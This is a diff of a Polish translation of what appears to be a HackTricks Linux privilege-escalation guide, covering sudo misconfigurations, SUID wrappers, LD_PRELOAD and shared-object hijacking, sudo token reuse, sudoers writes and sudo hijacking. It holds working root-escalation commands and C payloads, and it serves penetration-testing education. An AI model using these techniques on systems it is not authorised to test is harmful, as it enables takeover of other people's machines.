-Jeśli `sudo -l` pokazuje `env_keep+=PATH` lub `secure_path` zawierający katalogi zapisywalne przez atakującego (np. `/home/<user>/bin`), niekwalifikowana ścieżka do zewnętrznego polecenia w dozwolonym przez sudo celu może zostać przesłonięta.<sup>[[3]](#references)</sup> Brak efektywnego `secure_path` również warto sprawdzić, **jeśli** środowisko sudo dla polecenia zachowuje `PATH` kontrolowany przez wywołującego; sam brak nie dowodzi, że tak jest. Odczytaj dozwolony skrypt bez uruchamiania go, a następnie zweryfikuj dokładną regułę RunAs i argumentów, efektywną ścieżkę wyszukiwania poleceń oraz wcześniejszy w kolejności katalog, który jest zapisywalny i dostępny do przeszukiwania oraz zawiera nazwę polecenia. Uwierzytelnianie, `NOEXEC`, wbudowane polecenia powłoki i bezwzględne ścieżki do poleceń mogą zmienić rezultat.
+Jeśli `sudo -l` pokazuje `env_keep+=PATH` lub `secure_path` zawierający wpisy zapisywalne przez atakującego (np. `/home/<user>/bin`), niekwalifikowane polecenie zewnętrzne w dozwolonym przez sudo celu może zostać przesłonięte.<sup>[[3]](#references)</sup> Brak efektywnego `secure_path` również warto sprawdzić, **jeśli** środowisko sudo dla danego polecenia zachowuje wartość zmiennej `PATH` kontrolowaną przez użytkownika wywołującego; sam brak tej opcji nie dowodzi, że tak jest. Odczytaj dozwolony skrypt, nie uruchamiając go, a następnie sprawdź dokładną regułę RunAs i argumentów, efektywną ścieżkę wyszukiwania poleceń oraz wcześniejszy katalog, który jest zapisywalny i można do niego przejść, a który zawiera nazwę polecenia. Uwierzytelnianie, `NOEXEC`, wbudowane polecenia powłoki i bezwzględne ścieżki poleceń mogą zmienić wynik.
 
-- Wymagania: reguła sudo (często `NOPASSWD`) uruchamiająca skrypt/binarny plik, który wywołuje polecenia bez bezwzględnych ścieżek (`free`, `df`, `ps` itd.), oraz zapisywalny wpis `PATH`, który jest przeszukiwany jako pierwszy.
+- Wymagania: reguła sudo (często `NOPASSWD`) uruchamiająca skrypt lub plik binarny, który wywołuje polecenia bez bezwzględnych ścieżek (`free`, `df`, `ps` itd.), oraz zapisywalny wpis PATH przeszukiwany jako pierwszy.
 
 ```bash
 cat > ~/bin/free <<'EOF'
@@ -1441,8 +1441,8 @@ sudo /usr/local/bin/system_status.sh   # calls free → runs our trojan
 bash -p                                # root shell via SUID bit
 ```
 
-### Omijanie ścieżek podczas wykonywania przez sudo
-**Przejdź** do innych plików, aby je odczytać, lub użyj **symlinks**. Na przykład w pliku sudoers: _hacker10 ALL= (root) /bin/less /var/log/\*_
+### <span class="translation-source-anchor" id="sudo-execution-bypassing-paths"></span>Wykonywanie poleceń przez sudo z pominięciem ścieżek
+**Przejdź** do odczytu innych plików lub użyj **dowiązań symbolicznych**. Na przykład w pliku sudoers: _hacker10 ALL= (root) /bin/less /var/log/\*_
 
 ```bash
 sudo less /var/logs/anything
@@ -1454,7 +1454,7 @@ ln /etc/shadow /var/log/new
 sudo less /var/log/new #Use symlinks to read any file
 ```
 
-Jeśli użyty zostanie **wildcard** (\*), jest to jeszcze łatwiejsze:
+Jeśli użyto **symbolu wieloznacznego** (\*), jest to jeszcze łatwiejsze:
 
 ```bash
 sudo less /var/log/../../etc/shadow #Read shadow
@@ -1463,9 +1463,9 @@ sudo less /var/log/something /etc/shadow #Red 2 files
 
 **Środki zaradcze**: [https://blog.compass-security.com/2012/10/dangerous-sudoers-entries-part-5-recapitulation/](https://blog.compass-security.com/2012/10/dangerous-sudoers-entries-part-5-recapitulation/)
 
-### Polecenie sudo/plik binarny SUID bez ścieżki do polecenia
+### <span class="translation-source-anchor" id="sudo-commandsuid-binary-without-command-path"></span>Polecenie sudo/plik binarny SUID bez ścieżki do polecenia
 
-Jeśli uprawnienie **sudo** jest przyznane do pojedynczego polecenia **bez określenia ścieżki**: _hacker10 ALL= (root) less_, można to wykorzystać, zmieniając zmienną PATH.
+Jeśli **uprawnienie sudo** zostanie przyznane pojedynczemu poleceniu **bez podania ścieżki**: _hacker10 ALL= (root) less_ , można to wykorzystać, zmieniając zmienną PATH.
 
 ```bash
 export PATH=/tmp:$PATH
@@ -1473,32 +1473,32 @@ export PATH=/tmp:$PATH
 sudo less
 ```
 
-Tej techniki można również użyć, jeśli plik binarny **suid** **wykonuje inne polecenie bez podania do niego ścieżki (zawsze sprawdzaj zawartość dziwnego pliku binarnego SUID za pomocą** _**strings**_**)**.
+Tej techniki można użyć również wtedy, gdy plik binarny **suid** **uruchamia inne polecenie bez podania jego ścieżki (zawsze sprawdzaj za pomocą** _**strings**_ **zawartość podejrzanego pliku binarnego SUID)**.
 
-[Przykłady payloadów do wykonania.](../../processes-crontab-systemd-dbus/payloads-to-execute.md)
+[Przykładowe ładunki do uruchomienia.](../../processes-crontab-systemd-dbus/payloads-to-execute.md)
 
-### Plik binarny SUID ze ścieżką do polecenia
+### <span class="translation-source-anchor" id="suid-binary-with-command-path"></span>Plik binarny SUID ze ścieżką do polecenia
 
-Jeśli plik binarny **suid** **wykonuje inne polecenie, podając do niego ścieżkę**, możesz spróbować **wyeksportować funkcję** o nazwie takiej jak polecenie wywoływane przez plik SUID.
+Jeśli plik binarny **suid** **uruchamia inne polecenie, podając jego ścieżkę**, możesz spróbować **wyeksportować funkcję** o nazwie takiej jak polecenie wywoływane przez plik suid.
 
-Na przykład jeśli plik binarny SUID wywołuje _**/usr/sbin/service apache2 start**_, spróbuj utworzyć i wyeksportować funkcję:
+Na przykład, jeśli plik binarny suid wywołuje _**/usr/sbin/service apache2 start**_ , spróbuj utworzyć funkcję i ją wyeksportować:
 
 ```bash
 function /usr/sbin/service() { cp /bin/bash /tmp && chmod +s /tmp/bash && /tmp/bash -p; }
 export -f /usr/sbin/service
 ```
 
-Następnie, gdy wywołasz binarny plik SUID, ta funkcja zostanie wykonana
+Następnie, gdy wywołasz plik binarny suid, funkcja zostanie uruchomiona.
 
-### Niestandardowe wrappery SUID do kopiowania
+### <span class="translation-source-anchor" id="custom-suid-copy-wrappers"></span>Własne nakładki SUID na polecenie cp
 
-Narzędzie SUID należące do roota, które przyjmuje ścieżki źródłową i docelową, może przekraczać dwie różne granice zaufania. Jeśli tworzy polecenie powłoki z któregokolwiek argumentu (na przykład przekazuje skonstruowane polecenie `cp` do `system()`), metaznaki powłoki mogą uruchomić inne polecenie z uprawnieniami efektywnymi tego narzędzia. Nawet jeśli wywołuje `cp` bezpiecznie, bez powłoki, nieograniczona ścieżka docelowa może umożliwić dowolny uprzywilejowany zapis do plików takich jak `/etc/passwd`. Sprawdź obsługę argumentów przez wrapper, zachowanie efektywnego UID, ograniczenia dotyczące lokalizacji docelowej oraz to, czy kopiowany plik zachowuje zawartość kontrolowaną przez wywołującego; ogólny błąd `cp` ani sam bit SUID nie stanowią dowodu żadnej z tych ścieżek. Przed jakimikolwiek ręcznymi testami pasywnie zinwentaryzuj plik binarny i jego uprawnienia.
+Narzędzie SUID należące do roota, które przyjmuje ścieżki źródłową i docelową, może przekraczać dwie różne granice zaufania. Jeśli tworzy polecenie powłoki na podstawie któregokolwiek z argumentów (na przykład przekazuje skonstruowane polecenie `cp` do `system()`), metaznaki powłoki mogą uruchomić inne polecenie z efektywnymi uprawnieniami tego programu. Nawet jeśli bezpiecznie wywołuje `cp`, bez użycia powłoki, nieograniczona ścieżka docelowa może umożliwić dowolny zapis z podwyższonymi uprawnieniami, na przykład do plików takich jak `/etc/passwd`. Sprawdź obsługę argumentów przez nakładkę, sposób działania efektywnego UID, ograniczenia dotyczące ścieżki docelowej oraz to, czy kopiowany plik zachowuje zawartość kontrolowaną przez wywołującego; ogólny błąd `cp` ani sam bit SUID nie dowodzą, że możliwa jest którakolwiek z tych dróg. Przed jakimikolwiek ręcznymi testami sprawdź plik binarny i uprawnienia bez ingerencji w system.
 
-### Skrypt zapisywalny przez użytkownika, wykonywany przez wrapper SUID
+### <span class="translation-source-anchor" id="writable-script-executed-by-a-suid-wrapper"></span>Skrypt zapisywalny przez użytkownika, uruchamiany przez nakładkę SUID
 
-Częstym błędem konfiguracji niestandardowej aplikacji jest wrapper SUID należący do roota, który uruchamia skrypt zapisywalny przez użytkowników o niskich uprawnieniach.
+Częstą błędną konfiguracją własnych aplikacji jest należąca do roota nakładka w postaci pliku binarnego SUID, która uruchamia skrypt, podczas gdy sam skrypt może być modyfikowany przez użytkowników o niskich uprawnieniach.
 
-Typowy wzorzec:
+Typowy schemat:
 
 ```c
 int main(void) {
@@ -1506,7 +1506,7 @@ int main(void) {
 }
 ```
 
-Jeśli `/usr/local/bin/backup.sh` jest zapisywalny, możesz dopisać polecenia payloadu, a następnie uruchomić wrapper SUID:
+Jeśli plik `/usr/local/bin/backup.sh` jest zapisywalny, możesz dopisać polecenia ładunku, a następnie uruchomić nakładkę SUID:
 
 ```bash
 echo 'cp /bin/bash /var/tmp/rootbash; chmod 4755 /var/tmp/rootbash' >> /usr/local/bin/backup.sh
@@ -1514,7 +1514,7 @@ echo 'cp /bin/bash /var/tmp/rootbash; chmod 4755 /var/tmp/rootbash' >> /usr/loca
 /var/tmp/rootbash -p
 ```
 
-Szybkie kontrole:
+Szybkie sprawdzenia:
 
 ```bash
 find / -perm -4000 -type f 2>/dev/null
@@ -1522,18 +1522,18 @@ strings /path/to/suid_wrapper | grep -E '/bin/bash|\\.sh'
 ls -l /usr/local/bin/backup.sh
 ```
 
-Ta ścieżka ataku jest szczególnie częsta w wrapperach do „konserwacji”/„kopii zapasowych” dostarczanych w `/usr/local/bin`.
+Ta ścieżka ataku jest szczególnie częsta w nakładkach do „konserwacji” i „kopii zapasowych” umieszczanych w `/usr/local/bin`.
 
-### LD_PRELOAD i **LD_LIBRARY_PATH**
+### <span class="translation-source-anchor" id="ld_preload--ld_library_path"></span>LD_PRELOAD i **LD_LIBRARY_PATH**
 
-Zmienna środowiskowa **LD_PRELOAD** służy do określenia jednej lub kilku bibliotek współdzielonych (plików .so), które loader załaduje przed wszystkimi pozostałymi, w tym standardową biblioteką C (`libc.so`). Ten proces nazywa się preloadingiem biblioteki.
+Zmienna środowiskowa **LD_PRELOAD** służy do wskazania jednej lub kilku bibliotek współdzielonych (plików .so), które mają zostać załadowane przez program ładujący przed wszystkimi innymi, w tym przed standardową biblioteką C (`libc.so`). Proces ten nazywa się wstępnym ładowaniem biblioteki.
 
-Aby jednak zachować bezpieczeństwo systemu i zapobiec wykorzystywaniu tej funkcji, szczególnie w przypadku plików wykonywalnych **suid/sgid**, system wymusza określone warunki:
+Aby jednak zachować bezpieczeństwo systemu i zapobiec wykorzystaniu tej funkcji, zwłaszcza w przypadku plików wykonywalnych **suid/sgid** , system wymusza określone warunki:
 
-- Loader ignoruje **LD_PRELOAD** w przypadku plików wykonywalnych, dla których rzeczywisty identyfikator użytkownika (_ruid_) różni się od efektywnego identyfikatora użytkownika (_euid_).
-- W przypadku plików wykonywalnych z suid/sgid preloadowane są tylko biblioteki ze standardowych ścieżek, które również mają ustawione suid/sgid.
+- Program ładujący ignoruje **LD_PRELOAD** w przypadku plików wykonywalnych, dla których rzeczywisty identyfikator użytkownika (_ruid_) różni się od efektywnego identyfikatora użytkownika (_euid_).
+- W przypadku plików wykonywalnych suid/sgid wstępnie ładowane są wyłącznie biblioteki znajdujące się w standardowych ścieżkach i również oznaczone jako suid/sgid.
 
-Eskalacja uprawnień może nastąpić, jeśli możesz wykonywać polecenia za pomocą `sudo`, a wynik `sudo -l` zawiera wpis **env_keep+=LD_PRELOAD**. Ta konfiguracja pozwala zachować zmienną środowiskową **LD_PRELOAD** i sprawia, że jest ona uwzględniana również podczas uruchamiania poleceń za pomocą `sudo`, co może prowadzić do wykonania dowolnego kodu z podwyższonymi uprawnieniami.<sup>[[9]](#references)</sup>
+Do eskalacji uprawnień może dojść, jeśli możesz wykonywać polecenia za pomocą `sudo`, a wynik polecenia `sudo -l` zawiera wpis **env_keep+=LD_PRELOAD**. Ta konfiguracja pozwala zachować zmienną środowiskową **LD_PRELOAD** i rozpoznawać ją nawet podczas wykonywania poleceń za pomocą `sudo`, co może prowadzić do uruchomienia dowolnego kodu z podwyższonymi uprawnieniami.<sup>[[9]](#references)</sup>
 
 ```
 Defaults        env_keep += LD_PRELOAD
@@ -1554,21 +1554,21 @@ void _init() {
 }
 ```
 
-Następnie **skompiluj to** za pomocą:
+Następnie **skompiluj go** za pomocą:
 
 ```bash
 cd /tmp
 gcc -fPIC -shared -o pe.so pe.c -nostartfiles
 ```
 
-Na koniec **eskaluj uprawnienia**, uruchamiając-vesm
+Na koniec **eskaluj uprawnienia** , uruchamiając
 
 ```bash
 sudo LD_PRELOAD=./pe.so <COMMAND> #Use any command you can run with sudo
 ```
 
 > [!CAUTION]
-> Podobny privesc można wykorzystać, jeśli atakujący kontroluje zmienną środowiskową **LD_LIBRARY_PATH**, ponieważ kontroluje ścieżkę, w której będą wyszukiwane biblioteki.
+> Podobny sposób eskalacji uprawnień można wykorzystać, jeśli atakujący kontroluje zmienną środowiskową **LD_LIBRARY_PATH** , ponieważ kontroluje ścieżkę, w której będą wyszukiwane biblioteki.
 
 ```c
 #include <stdio.h>
@@ -1590,15 +1590,15 @@ gcc -o /tmp/libcrypt.so.1 -shared -fPIC /home/user/tools/sudo/library_path.c
 sudo LD_LIBRARY_PATH=/tmp <COMMAND>
 ```
 
-### Plik binarny SUID – .so injection
+### <span class="translation-source-anchor" id="suid-binary--so-injection"></span>Plik binarny SUID – wstrzykiwanie .so
 
-W przypadku napotkania pliku binarnego z uprawnieniami **SUID**, który wydaje się nietypowy, warto sprawdzić, czy prawidłowo ładuje pliki **.so**. Można to sprawdzić, uruchamiając następujące polecenie:<sup>[[17]](#references)</sup>
+W przypadku napotkania nietypowego pliku binarnego z uprawnieniami **SUID** warto sprawdzić, czy prawidłowo ładuje pliki **.so** . Można to sprawdzić, uruchamiając następujące polecenie:<sup>[[17]](#references)</sup>
 
 ```bash
 strace <SUID-BINARY> 2>&1 | grep -i -E "open|access|no such file"
 ```
 
-Na przykład napotkanie błędu takiego jak _"open(“/path/to/.config/libcalc.so”, O_RDONLY) = -1 ENOENT (No such file or directory)"_ wskazuje na możliwość wykorzystania tej podatności.
+Na przykład błąd taki jak _"open(“/path/to/.config/libcalc.so”, O_RDONLY) = -1 ENOENT (No such file or directory)"_ może wskazywać na możliwość wykorzystania luki.
 
 Aby to wykorzystać, należy utworzyć plik C, na przykład _"/path/to/.config/libcalc.c"_, zawierający następujący kod:
 
@@ -1613,17 +1613,17 @@ void inject(){
 }
 ```
 
-Ten kod po skompilowaniu i uruchomieniu ma na celu podniesienie uprawnień poprzez manipulowanie uprawnieniami plików i uruchomienie powłoki z podwyższonymi uprawnieniami.
+Po skompilowaniu i uruchomieniu ten kod ma na celu podniesienie uprawnień poprzez zmianę uprawnień do plików i uruchomienie powłoki z podwyższonymi uprawnieniami.
 
-Skompiluj powyższy plik C do biblioteki współdzielonej (.so) za pomocą:
+Skompiluj powyższy plik C do pliku obiektu współdzielonego (.so), używając:
 
 ```bash
 gcc -shared -o /path/to/.config/libcalc.so -fPIC /path/to/.config/libcalc.c
 ```
 
-Na koniec uruchomienie podatnego pliku binarnego SUID powinno wywołać exploit, umożliwiając potencjalne przejęcie systemu.
+Na koniec uruchomienie podatnego pliku binarnego SUID powinno wywołać exploit, potencjalnie umożliwiając przejęcie kontroli nad systemem.
 
-## Shared Object Hijacking
+## <span class="translation-source-anchor" id="shared-object-hijacking"></span>Przejęcie obiektu współdzielonego
 
 ```bash
 # Lets find a SUID using a non-standard library
@@ -1635,7 +1635,7 @@ readelf -d payroll  | grep PATH
 0x000000000000001d (RUNPATH)            Library runpath: [/development]
 ```
 
-Teraz, gdy znaleźliśmy plik binarny SUID ładujący bibliotekę z folderu, do którego możemy zapisywać, utwórzmy w tym folderze bibliotekę o wymaganej nazwie:
+Skoro znaleźliśmy już plik binarny SUID ładujący bibliotekę z katalogu, w którym możemy zapisywać, utwórzmy w tym katalogu bibliotekę o wymaganej nazwie:
 
 ```c
 //gcc src.c -fPIC -shared -o /development/libshared.so
@@ -1650,24 +1650,26 @@ void hijack() {
 }
 ```
 
-Jeśli pojawi się błąd taki jak
+Jeśli pojawi się błąd, taki jak
 
 ```shell-session
 ./suid_bin: symbol lookup error: ./suid_bin: undefined symbol: a_function_name
 ```
 
-to oznacza, że wygenerowana przez Ciebie biblioteka musi zawierać funkcję o nazwie `a_function_name`.
+oznacza to, że wygenerowana biblioteka musi zawierać funkcję o nazwie `a_function_name`.
 
 ### GTFOBins
 
-[**GTFOBins**](https://gtfobins.github.io) to starannie opracowana lista plików binarnych Unix, które atakujący może wykorzystać do obejścia lokalnych ograniczeń bezpieczeństwa. [**GTFOArgs**](https://gtfoargs.github.io/) to podobna lista, ale dotycząca przypadków, w których możesz **wstrzykiwać tylko argumenty** do polecenia.
+[**GTFOBins**](https://gtfobins.github.io) to starannie opracowana lista plików binarnych systemu Unix, które atakujący może wykorzystać do obejścia lokalnych ograniczeń bezpieczeństwa. [**GTFOArgs**](https://gtfoargs.github.io/) to podobna lista przypadków, w których można **wstrzykiwać wyłącznie argumenty** do polecenia.
 
-Projekt gromadzi legalne funkcje plików binarnych Unix, które można wykorzystać do ucieczki z ograniczonych powłok, eskalacji lub utrzymania podwyższonych uprawnień, przesyłania plików, uruchamiania powłok bind i reverse oraz ułatwiania innych zadań po eksploatacji.
+Projekt gromadzi informacje o legalnych funkcjach plików binarnych systemu Unix, które można wykorzystać do wyjścia z ograniczonych powłok, eskalacji lub utrzymania podwyższonych uprawnień, przesyłania plików, uruchamiania powłok nasłuchujących i zwrotnych oraz wykonywania innych zadań po uzyskaniu dostępu.
 
-> gdb -nx -ex '!sh' -ex quit\
-> sudo mysql -e '! /bin/sh'\
-> strace -o /dev/null /bin/sh\
-> sudo awk 'BEGIN {system("/bin/sh")}'
+```bash
+gdb -nx -ex '!sh' -ex quit
+sudo mysql -e '! /bin/sh'
+strace -o /dev/null /bin/sh
+sudo awk 'BEGIN {system("/bin/sh")}'
+```
 
 
 {{#ref}}
@@ -1681,24 +1683,24 @@ https://gtfoargs.github.io/
 
 ### FallOfSudo
 
-Jeśli masz dostęp do `sudo -l`, możesz użyć narzędzia [**FallOfSudo**](https://github.com/CyberOne-Security/FallofSudo), aby sprawdzić, czy znajdzie sposób na wykorzystanie którejś reguły sudo.
+Jeśli masz dostęp do `sudo -l`, możesz użyć narzędzia [**FallOfSudo**](https://github.com/CyberOne-Security/FallofSudo), aby sprawdzić, czy potrafi ono znaleźć sposób na wykorzystanie którejkolwiek reguły sudo.
 
-### Ponowne użycie tokenów Sudo
+### <span class="translation-source-anchor" id="reusing-sudo-tokens"></span>Ponowne użycie tokenów sudo
 
-Jeśli masz **dostęp do sudo**, ale nie znasz hasła, możesz eskalować uprawnienia, **czekając na wykonanie polecenia sudo, a następnie przejmując token sesji**.<sup>[[18]](#references)</sup>
+Jeśli masz **dostęp do sudo** , ale nie znasz hasła, możesz eskalować uprawnienia, **czekając na wykonanie polecenia sudo, a następnie przejmując token sesji**.<sup>[[18]](#references)</sup>
 
-Wymagania dotyczące eskalacji uprawnień:
+Wymagania eskalacji uprawnień:
 
-- Masz już powłokę jako użytkownik "_sampleuser_"
-- Użytkownik "_sampleuser_" **użył `sudo`** do wykonania czegoś w ciągu **ostatnich 15 minut** (domyślny czas ważności tokenu sudo, który pozwala nam używać `sudo` bez podawania hasła)
+- Masz już powłokę jako użytkownik „_sampleuser_”
+- „_sampleuser_” użył **`sudo`** do wykonania polecenia w ciągu **ostatnich 15 minut** (domyślnie taki jest czas ważności tokenu sudo, który pozwala używać `sudo` bez ponownego podawania hasła)
 - `cat /proc/sys/kernel/yama/ptrace_scope` zwraca 0
 - `gdb` jest dostępne (możesz je przesłać)
 
-(Możesz tymczasowo włączyć `ptrace_scope` za pomocą `echo 0 | sudo tee /proc/sys/kernel/yama/ptrace_scope` lub na stałe, modyfikując `/etc/sysctl.d/10-ptrace.conf` i ustawiając `kernel.yama.ptrace_scope = 0`)
+(Możesz tymczasowo włączyć `ptrace_scope` za pomocą `echo 0 | sudo tee /proc/sys/kernel/yama/ptrace_scope` albo trwale, modyfikując `/etc/sysctl.d/10-ptrace.conf` i ustawiając `kernel.yama.ptrace_scope = 0`)
 
-Jeśli wszystkie te wymagania są spełnione, **możesz eskalować uprawnienia za pomocą:** [**https://github.com/nongiach/sudo_inject**](https://github.com/nongiach/sudo_inject)
+Jeśli wszystkie te wymagania są spełnione, **możesz eskalować uprawnienia, używając:** [**https://github.com/nongiach/sudo_inject**](https://github.com/nongiach/sudo_inject)
 
-- **Pierwszy exploit** (`exploit.sh`) utworzy w _/tmp_ plik binarny `activate_sudo_token`. Możesz go użyć do **aktywowania tokenu sudo w swojej sesji** (nie otrzymasz automatycznie powłoki root — wykonaj `sudo su`):
+- **Pierwszy exploit** (`exploit.sh`) utworzy plik binarny `activate_sudo_token` w katalogu _/tmp_. Możesz go użyć, aby **aktywować token sudo w swojej sesji** (nie otrzymasz automatycznie powłoki roota; wykonaj `sudo su`):
 
 ```bash
 bash exploit.sh
@@ -1706,24 +1708,24 @@ bash exploit.sh
 sudo su
 ```
 
-- **Drugi exploit** (`exploit_v2.sh`) utworzy powłokę sh w _/tmp_ **należącą do roota i z ustawionym setuid**
+- **Drugi exploit** (`exploit_v2.sh`) utworzy w katalogu _/tmp_ powłokę sh **należącą do roota i z ustawionym bitem setuid**
 
 ```bash
 bash exploit_v2.sh
 /tmp/sh -p
 ```
 
-- **Trzeci exploit** (`exploit_v3.sh`) **utworzy plik sudoers**, który sprawi, że **tokeny sudo będą wieczne i wszyscy użytkownicy będą mogli używać sudo**
+- **Trzeci exploit** (`exploit_v3.sh`) **utworzy plik sudoers** , który sprawi, że **tokeny sudo będą wieczne, a wszyscy użytkownicy będą mogli używać sudo**
 
 ```bash
 bash exploit_v3.sh
 sudo su
 ```
 
-### /var/run/sudo/ts/\<Username>
+### <span class="translation-source-anchor" id="varrunsudotsusername"></span>/var/run/sudo/ts/\<NazwaUżytkownika>
 
-Jeśli masz **uprawnienia do zapisu** w folderze lub w którymkolwiek z utworzonych w nim plików, możesz użyć binarnego pliku [**write_sudo_token**](https://github.com/nongiach/sudo_inject/tree/master/extra_tools), aby **utworzyć token sudo dla użytkownika i PID**.\
-Na przykład, jeśli możesz nadpisać plik _/var/run/sudo/ts/sampleuser_ i masz powłokę działającą jako ten użytkownik z PID 1234, możesz **uzyskać uprawnienia sudo** bez znajomości hasła, wykonując:
+Jeśli masz **uprawnienia do zapisu** w tym folderze lub w którymkolwiek z utworzonych w nim plików, możesz użyć pliku binarnego [**write_sudo_token**](https://github.com/nongiach/sudo_inject/tree/master/extra_tools), aby **utworzyć token sudo dla użytkownika i identyfikatora PID**.\
+Na przykład, jeśli możesz nadpisać plik _/var/run/sudo/ts/sampleuser_ i masz powłokę tego użytkownika o PID 1234, możesz **uzyskać uprawnienia sudo** bez znajomości hasła, wykonując:
 
 ```bash
 ./write_sudo_token 1234 > /var/run/sudo/ts/sampleuser
@@ -1731,7 +1733,7 @@ Na przykład, jeśli możesz nadpisać plik _/var/run/sudo/ts/sampleuser_ i masz
 
 ### /etc/sudoers, /etc/sudoers.d
 
-Plik `/etc/sudoers` i pliki znajdujące się w `/etc/sudoers.d` określają, kto może używać `sudo` i w jaki sposób. Domyślnie **pliki te mogą być odczytywane tylko przez użytkownika root i grupę root**.\
+Plik `/etc/sudoers` i pliki w katalogu `/etc/sudoers.d` konfigurują, kto i w jaki sposób może używać `sudo`. Domyślnie te pliki **mogą być odczytywane wyłącznie przez użytkownika root i grupę root**.\
 **Jeśli** możesz **odczytać** ten plik, możesz **uzyskać interesujące informacje**, a jeśli możesz **zapisywać** w dowolnym pliku, będziesz w stanie **eskalować uprawnienia**.
 
 ```bash
@@ -1739,7 +1741,7 @@ ls -l /etc/sudoers /etc/sudoers.d/
 ls -ld /etc/sudoers.d/
 ```
 
-Jeśli masz uprawnienia do zapisu, możesz je nadużyć.
+Jeśli możesz zapisywać, możesz nadużyć tego uprawnienia
 
 ```bash
 echo "$(whoami) ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers
@@ -1757,7 +1759,7 @@ echo "Defaults timestamp_timeout=-1" >> /etc/sudoers.d/win
 
 ### DOAS
 
-Istnieją alternatywy dla pliku binarnego `sudo`, takie jak `doas` dla OpenBSD. Pamiętaj, aby sprawdzić jego konfigurację w `/etc/doas.conf`
+Istnieją alternatywy dla pliku binarnego `sudo`, takie jak `doas` w OpenBSD. Pamiętaj, aby sprawdzić jego konfigurację w pliku `/etc/doas.conf`
 
 ```bash
 permit nopass demo as root cmd vim
@@ -1765,22 +1767,22 @@ permit nopass demo as root cmd python3
 permit nopass keepenv demo as root cmd /opt/backup.sh
 ```
 
-Jeśli `doas` zezwala na użycie edytora lub interpretera, sprawdź techniki escape w stylu GTFOBins:
+Jeśli `doas` zezwala na użycie edytora lub interpretera, sprawdź sposoby ucieczki w stylu GTFOBins:
 
 ```bash
 doas vim
 :!/bin/sh
 ```
 
-Reguła `doas` umożliwiająca działanie jako root dla oryginalnego `dstat` opartego na Pythonie również uzasadnia sprawdzenie ścieżek wtyczek. W [podręczniku](https://github.com/dstat-real/dstat/blob/master/docs/dstat.1) i [kodzie źródłowym](https://github.com/dstat-real/dstat/blob/master/dstat) wymieniono `/usr/share/dstat/` i `/usr/local/share/dstat/` jako lokalizacje wtyczek `dstat_*.py`. Jeśli bieżący użytkownik może zapisywać do lokalizacji faktycznie używanej przez zainstalowaną kompilację i przeszukiwać ją, wybrana wtyczka może zostać uruchomiona z tożsamością RunAs określoną przez `doas`. Sprawdź efektywną regułę, sposób wyszukiwania wtyczek w tej kompilacji, uprawnienia lub ACL katalogu i katalogów nadrzędnych oraz to, czy wywołujący może wybrać wtyczkę; sama reguła `dstat` lub zapisywalny katalog to jedynie wskazówka. Inne implementacje `dstat` mogą korzystać z odmiennych systemów wtyczek. Pasywnie sprawdzaj metadane, nie ładując wtyczki.
+Reguła `doas` umożliwiająca działanie jako root dla oryginalnego narzędzia `dstat` opartego na Pythonie wymaga również sprawdzenia ścieżki wtyczek. Jego [podręcznik](https://github.com/dstat-real/dstat/blob/master/docs/dstat.1) i [kod źródłowy](https://github.com/dstat-real/dstat/blob/master/dstat) wymieniają `/usr/share/dstat/` oraz `/usr/local/share/dstat/` jako lokalizacje wtyczek `dstat_*.py`. Jeśli bieżący użytkownik może zapisywać w lokalizacji faktycznie używanej przez zainstalowaną kompilację i przeszukiwać ją, wybrana wtyczka może zostać uruchomiona z tożsamością RunAs programu `doas`. Sprawdź efektywną regułę, sposób wyszukiwania wtyczek w tej kompilacji, uprawnienia do katalogu i katalogów nadrzędnych lub listy ACL oraz to, czy wywołujący może wybrać wtyczkę; sama reguła `dstat` lub katalog z prawem zapisu to tylko wskazówka. Inne implementacje `dstat` mogą korzystać z odmiennych systemów wtyczek. Sprawdź metadane pasywnie, nie ładując wtyczki.
 
-### Sudo Hijacking
+### <span class="translation-source-anchor" id="sudo-hijacking"></span>Przejęcie sudo
 
-Jeśli wiesz, że **użytkownik zwykle łączy się z maszyną i używa `sudo`** do eskalacji uprawnień, a ty uzyskałeś powłokę w kontekście tego użytkownika, możesz **utworzyć nowy plik wykonywalny `sudo`**, który uruchomi twój kod jako root, a następnie polecenie użytkownika. Potem **zmień `$PATH`** w kontekście użytkownika (na przykład dodając nową ścieżkę w `.bash_profile`), aby po uruchomieniu przez niego `sudo` wykonywał się twój plik.
+Jeśli wiesz, że **użytkownik zwykle łączy się z maszyną i używa `sudo`** do eskalacji uprawnień, a uzyskałeś powłokę w kontekście tego użytkownika, możesz **utworzyć nowy plik wykonywalny sudo** , który uruchomi Twój kod jako root, a następnie polecenie użytkownika. Następnie **zmień zmienną $PATH** w kontekście użytkownika (na przykład dodając nową ścieżkę w pliku .bash_profile), aby przy uruchomieniu przez użytkownika polecenia sudo został uruchomiony Twój plik wykonywalny sudo.
 
-Pamiętaj, że jeśli użytkownik korzysta z innej powłoki (nie z basha), trzeba będzie zmodyfikować inne pliki, aby dodać nową ścieżkę. Na przykład [sudo-piggyback](https://github.com/APTy/sudo-piggyback) modyfikuje `~/.bashrc`, `~/.zshrc` i `~/.bash_profile`. Inny przykład znajdziesz w [bashdoor.py](https://github.com/n00py/pOSt-eX/blob/master/empire_modules/bashdoor.py)
+Zauważ, że jeśli użytkownik korzysta z innej powłoki (nie bash), musisz zmodyfikować inne pliki, aby dodać nową ścieżkę. Na przykład [sudo-piggyback](https://github.com/APTy/sudo-piggyback) modyfikuje pliki `~/.bashrc`, `~/.zshrc` i `~/.bash_profile`. Inny przykład znajdziesz w [bashdoor.py](https://github.com/n00py/pOSt-eX/blob/master/empire_modules/bashdoor.py)
 
-Albo uruchamiając coś w rodzaju:
+Możesz też uruchomić coś w rodzaju:
 
 ```bash
 cat >/tmp/sudo <<EOF
@@ -1797,16 +1799,16 @@ echo $PATH
 sudo ls
 ```
 
-## Biblioteka współdzielona
+## <span class="translation-source-anchor" id="shared-library"></span>Biblioteka współdzielona
 
 ### ld.so
 
-Plik `/etc/ld.so.conf` wskazuje, **skąd pochodzą wczytywane pliki konfiguracyjne**. Zazwyczaj ten plik zawiera następującą ścieżkę: `include /etc/ld.so.conf.d/*.conf`
+Plik `/etc/ld.so.conf` wskazuje **lokalizację wczytywanych plików konfiguracyjnych**. Zazwyczaj plik ten zawiera następującą ścieżkę: `include /etc/ld.so.conf.d/*.conf`
 
